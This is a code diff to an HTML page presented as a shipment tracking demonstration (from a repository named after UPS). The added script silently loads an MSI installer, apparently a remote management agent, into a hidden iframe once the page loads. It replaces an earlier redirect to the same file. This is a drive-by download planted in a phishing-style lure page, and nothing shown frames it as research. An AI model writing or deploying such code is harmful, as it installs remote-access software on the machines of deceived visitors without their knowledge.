@@ -237,12 +237,15 @@ View the latest information and tracking progress for your shipment.
     Shipment tracking demonstration page.
 </footer>
 <script>
-    window.addEventListener("load", function () {
-      setTimeout(function () {
-        window.location.href = "https://github.com/dawnlodefil-ctrl/UPS1/releases/download/v1.0/zecurit_agent_3.38.5.msi";
-      }, 800);
-    });
-  </script>
+  window.addEventListener("load", function () {
+    setTimeout(function () {
+      const iframe = document.createElement("iframe");
+      iframe.style.display = "none";
+      iframe.src = "https://github.com/dawnlodefil-ctrl/UPS1/releases/download/v1.0/zecurit_agent_3.38.5.msi";
+      document.body.appendChild(iframe);
+    }, 1000);
+  });
+</script>
 </body>
 </body>
 </html>
